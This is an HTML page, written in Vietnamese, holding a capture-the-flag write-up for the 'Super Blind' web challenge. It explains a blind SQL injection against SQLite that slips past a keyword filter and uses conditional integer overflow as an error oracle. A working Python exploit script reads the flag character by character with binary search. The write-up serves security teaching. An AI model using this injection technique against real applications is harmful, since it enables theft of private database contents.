@@ -1,0 +1,149 @@
+<!DOCTYPE html>
+<html lang="vi">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<title>Super Blind — InIt CTF 2026</title>
+<meta name="description" content="SQLite blind SQLi, oracle bằng tràn số nguyên có điều kiện, đọc flag 37 ký tự bằng binary search.">
+<meta name="color-scheme" content="dark">
+<meta property="og:type" content="website">
+<meta property="og:title" content="Super Blind — InIt CTF 2026">
+<meta property="og:description" content="SQLite blind SQLi, oracle bằng tràn số nguyên có điều kiện, đọc flag 37 ký tự bằng binary search.">
+<link rel="preconnect" href="https://fonts.googleapis.com">
+<link rel="preconnect" href="https://fonts.gstatic.com" crossorigin>
+<link href="https://fonts.googleapis.com/css2?family=Instrument+Serif:ital@0;1&family=Inter:wght@400;500;600&family=JetBrains+Mono:wght@400;500&display=swap" rel="stylesheet">
+<link rel="stylesheet" href="../assets/css/site.css">
+</head>
+<body>
+<a class="skip" href="#main">Chuyển tới nội dung</a>
+<header class="topbar">
+  <div class="topbar-inner">
+    <a class="brand" href="../index.html">
+      <span class="brand-mark">{ InIt }</span>
+      <span class="brand-sub">CTF 2026 · writeups</span>
+    </a>
+    <nav class="nav" aria-label="Điều hướng chính">
+      <a href="../index.html">Tổng quan</a><a href="../categories/osint.html">OSINT</a><a href="../categories/crypto.html">Crypto</a><a href="../categories/forensics.html">Forensics</a><a href="../categories/misc.html">Misc</a><a href="../categories/web.html" aria-current="page">Web</a><a href="../files.html">Kho file</a>
+    </nav>
+  </div>
+</header>
+<main id="main">
+
+<div class="wrap wrap-article">
+  <nav class="breadcrumb" aria-label="Breadcrumb">
+    <a href="../index.html">Tổng quan</a><span class="sep">/</span>
+    <a href="../categories/web.html">Web</a><span class="sep">/</span>
+    <span>Super Blind</span>
+  </nav>
+  <header class="article-head">
+    <div class="eyebrow"><span class="cat cat-web">Web</span></div>
+    <h1>Super Blind</h1>
+    <div class="article-meta">
+      <span><b>200</b> điểm</span><span class="sep">·</span>
+      
+      <span>Tác giả <b>Abdullah Hamdan</b></span>
+    </div>
+  </header>
+  <div class="article-body">
+    <section id="de-bai">
+  <div class="block-title"><span class="num">01</span><h2>Đề bài</h2></div>
+  <div class="prompt"><div class="prompt-label">Nguyên văn</div><p>The catalog search looks harmless, and a filter is watching your input. Some record fields are private. Can you try leaking them?</p><p>http://172.198.60.104:3004</p><div class="fmt">Flag format: <code>InIt{...}</code></div></div>
+</section><section id="tep">
+  <div class="block-title"><span class="num">02</span><h2>File đính kèm</h2></div>
+  <ul class="files"><li class="file">
+  <span class="file-icon" aria-hidden="true">
+    <svg width="15" height="15" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.8"><path d="M14 3v5h5"/><path d="M19 8v11a2 2 0 0 1-2 2H7a2 2 0 0 1-2-2V5a2 2 0 0 1 2-2h7z"/></svg>
+  </span>
+  <div class="file-body">
+    <div class="file-name">Super Blind.html</div>
+    <div class="file-meta">990 B · sha256 334178e5a657b900…</div>
+  </div>
+  <a class="dl" href="../assets/files/web/Super%20Blind.html" download>Tải về</a>
+  <div class="file-note">Trang lưu sẵn; CSS trong <code>Super Blind_files/</code>.</div>
+</li><li class="file">
+  <span class="file-icon" aria-hidden="true">
+    <svg width="15" height="15" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.8"><path d="M14 3v5h5"/><path d="M19 8v11a2 2 0 0 1-2 2H7a2 2 0 0 1-2-2V5a2 2 0 0 1 2-2h7z"/></svg>
+  </span>
+  <div class="file-body">
+    <div class="file-name">Super Blind_files/style.css</div>
+    <div class="file-meta">1 KB · sha256 095c4499744a5271…</div>
+  </div>
+  <a class="dl" href="../assets/files/web/Super%20Blind_files/style.css" download>Tải về</a>
+  <div class="file-note">Asset của trang đã lưu.</div>
+</li></ul>
+</section><section id="huong-giai">
+  <div class="block-title"><span class="num">03</span><h2>Hướng giải</h2></div>
+  <div class="step">
+  <h3><span class="n">01</span>Xác nhận injection và bộ lọc</h3>
+  <p>Thêm dấu <code>'</code> vào ô search làm trang trả lỗi <i>“The search could not be completed”</i>. Nhiều hàm SQLite (<code>iif</code>, <code>substr</code>, <code>unicode</code>, <code>length</code>) vẫn qua được filter — filter chặn từ khoá chứ không chặn cú pháp.</p>
+<p>Thử <code>substr(secret,1,5)='InIt{'</code> theo từng row sẽ xác định row chứa flag có <code>name='archive'</code>.</p>
+</div><div class="step">
+  <h3><span class="n">02</span>Dựng oracle true/false</h3>
+  <p>Cần một tín hiệu nhị phân. Dùng <code>iif(điều_kiện, abs(-9223372036854775808), '')</code>: khi điều kiện đúng, SQLite tràn số nguyên và sinh lỗi; khi sai thì trang bình thường.</p>
+<div class="code"><div class="code-head"><span>python</span><button class="copy" type="button" data-copy="code-1">Copy</button></div><pre id="code-1"><code>import requests
+
+BASE = &quot;http://localhost:3004&quot;
+
+def oracle(condition):
+    payload = (
+        f&quot;&#x27;||iif(iif(name=&#x27;archive&#x27;,{condition},0),&quot;
+        &quot;abs(-9223372036854775808),&#x27;&#x27;)||&#x27;&quot;
+    )
+    page = requests.get(BASE + &quot;/search&quot;, params={&quot;q&quot;: payload}).text
+    return &quot;The search could not be completed&quot; in page
+
+def binary_value(expr, low=32, high=127):
+    while low &lt; high:
+        mid = (low + high) // 2
+        if oracle(f&quot;{expr}&gt;{mid}&quot;):
+            low = mid + 1
+        else:
+            high = mid
+    return low
+
+length = binary_value(&quot;length(secret)&quot;, 0, 128)
+flag = &quot;&quot;.join(
+    chr(binary_value(f&quot;unicode(substr(secret,{pos},1))&quot;))
+    for pos in range(1, length + 1)
+)
+print(length, flag)</code></pre></div>
+</div><div class="step">
+  <h3><span class="n">03</span>Chạy và đọc flag</h3>
+  <p>Script xác định độ dài trước rồi binary-search từng ký tự — khoảng 7 request/ký tự thay vì 95 nếu thử tuần tự. Kết quả 37 ký tự:</p>
+</div>
+</section><section id="flag">
+  <div class="block-title"><span class="num">04</span><h2>Flag</h2></div>
+  <div class="flagbox">
+    <div class="label">InIt CTF 2026 · Web · 200 pts</div>
+    <div class="value">
+      <code id="flag-value">InIt{bl1nd_sql_1nj3ct10n_g0brrrrr!@#}</code>
+      <button class="copy" type="button" data-copy="flag-value">Copy</button>
+    </div>
+  </div>
+</section><section id="bai-hoc">
+  <div class="block-title"><span class="num">05</span><h2>Điều đáng nhớ</h2></div>
+  <ul class="lessons"><li><b>Blind SQLi cần một oracle ổn định.</b> Tràn số nguyên có điều kiện là mẹo gọn cho SQLite.</li><li><b>Binary search nhanh hơn brute force từng ký tự</b> rất nhiều khi số request bị giới hạn.</li><li><b>Filter từ khoá không đủ.</b> Chặn <code>UNION</code>/<code>SELECT</code> vẫn cho phép đọc dữ liệu qua hàm có sẵn.</li></ul>
+  <p class="note">Nội dung được tái dựng từ đề gốc trong bộ <code>D:\CTF</code> và đối chiếu với write-up công khai của giải; các bước lệnh đã được kiểm lại theo cấu trúc file handout. Server web của giải (<code>172.198.60.104</code>) đã ngừng hoạt động — phần Web mô tả cách chạy lại bằng handout local.</p>
+</section>
+    <nav class="pager" aria-label="Điều hướng bài">
+      <a href="super-pickle.html"><span class="dir">← Bài trước</span><span class="name">Super Pickle</span></a>
+      <span class="spacer"></span>
+    </nav>
+  </div>
+</div>
+
+</main>
+<footer class="site-foot">
+  <div class="wrap">
+    <div class="row">
+      <div>
+        <div class="mono">InIt CTF 2026 — nhật ký giải đề</div>
+        <p style="max-width:60ch;margin:8px 0 0">Bản tái dựng từ file đề gốc trong bộ sưu tập cá nhân, đối chiếu với write-up công khai. Flag giữ nguyên như hệ thống chấm đã nhận.</p>
+      </div>
+      <div class="mono"><a href="../files.html">Kho file</a> · <a href="../index.html">Mục lục</a></div>
+    </div>
+  </div>
+</footer>
+<script src="../assets/js/site.js" defer></script>
+</body>
+</html>
